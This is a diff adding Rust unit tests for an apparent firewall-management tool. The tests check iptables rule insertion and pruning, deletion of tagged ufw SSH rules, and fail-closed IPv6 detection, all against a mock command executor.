+    fn b20_iptables_insert_first_then_prune_stale_by_number() {
+        // Plan order: insert before prune, no delete-by-spec.
+        let steps = abox_jump_steps("iptables");
+        let argv: Vec<String> = steps.iter().map(|s| s.argv.join(" ")).collect();
+        assert_eq!(
+            argv,
+            vec!["iptables -I INPUT 1 -j ABOX", "iptables -S INPUT"]
+        );
+        // Post-insert snapshot: jump first, stale duplicate at
+        // rule 3. Prune deletes rule 3 by number only.
+        let canned = "-P INPUT ACCEPT\n-A INPUT -j ABOX\n-A INPUT -p tcp --dport 443 -j ACCEPT\n-A INPUT -j ABOX\n";
+        let mut rec = RecordExecutor::new().respond("iptables -S INPUT", canned);
+        run_steps(&mut rec, &steps, "test").unwrap();
+        let log = rec.log();
+        assert!(log.contains(&"iptables -D INPUT 3".to_string()), "{log:?}");
+        assert!(!log.iter().any(|l| l.contains("-D INPUT -j")), "{log:?}");
+        assert!(
+            !log.iter().any(|l| l.contains("-I INPUT")),
+            "insert must skip when jump already first: {log:?}"
+        );
+        // Snapshot with the jump not first is loud, not blessed.
+        let bad = "-P INPUT ACCEPT\n-A INPUT -p tcp --dport 443 -j ACCEPT\n-A INPUT -j ABOX\n";
+        let mut rec = RecordExecutor::new().respond("iptables -S INPUT", bad);
+        assert!(prune_stale_abox_jumps(&mut rec, "iptables").is_err());
+        // Already-first with no duplicates: zero deletes.
+        let clean = "-P INPUT ACCEPT\n-A INPUT -j ABOX\n-A INPUT -p tcp --dport 443 -j ACCEPT\n";
+        let mut rec = RecordExecutor::new().respond("iptables -S INPUT", clean);
+        prune_stale_abox_jumps(&mut rec, "iptables").unwrap();
+        assert!(
+            !rec.log().iter().any(|l| l.contains("-D INPUT")),
+            "{:?}",
+            rec.log()
+        );
+    }
+
+    #[test]
+    fn b20_ufw_numbered_ssh_parse_and_delete_descending() {
+        let out = "Status: active\n\n     To                         Action      From\n     --                         ------      ----\n[ 1] 22/tcp                     ALLOW IN    Anywhere                   # abox-ssh-final\n[ 2] 443/tcp                    ALLOW IN    Anywhere                   # abox-443-tcp\n[ 3] 22/tcp                     ALLOW IN    Anywhere                   # abox-ssh\n[ 4] 22/tcp (v6)                ALLOW IN    Anywhere (v6)              # abox-ssh\n[ 5] 2222/tcp                   ALLOW IN    Anywhere                   # abox-ssh\n[ 6] 22/tcp                     ALLOW IN    Anywhere\n";
+        assert_eq!(ufw_numbered_ssh_rules(out, 22, "abox-ssh"), vec![3, 4]);
+        assert_eq!(ufw_numbered_ssh_rules(out, 22, "abox-ssh-final"), vec![1]);
+        let mut rec = RecordExecutor::new().respond("ufw status numbered", out);
+        ufw_delete_ssh_comment(&mut rec, 22, "abox-ssh").unwrap();
+        let log = rec.log();
+        let del4 = log
+            .iter()
+            .position(|l| l == "ufw --force delete 4")
+            .unwrap();
+        let del3 = log
+            .iter()
+            .position(|l| l == "ufw --force delete 3")
+            .unwrap();
+        assert!(del4 < del3, "descending deletes: {log:?}");
+    }
+
+    #[test]
+    fn b20_ipv6_read_error_fails_closed_on_prod_root() {
+        let missing = Path::new("/tmp/abox-b20-no-such-if-inet6");
+        assert!(ipv6_enabled_at(missing, true), "prod root: error = present");
+        assert!(
+            !ipv6_enabled_at(missing, false),
+            "sandbox: NotFound = absent"
+        );
+        let dir = tmp_root("b20-ipv6");
+        let empty = dir.join("if_inet6");
+        std::fs::write(&empty, "").unwrap();
+        assert!(!ipv6_enabled_at(&empty, true));
+        std::fs::write(&empty, "0000 01 80 10 80       lo\n").unwrap();
+        assert!(ipv6_enabled_at(&empty, true));
+        // Sandbox root without proc stays no-IPv6 (gate drops v6).
+        assert!(!ipv6_enabled(&dir));
+        let _ = std::fs::remove_dir_all(&dir);
     }
 
     #[test]
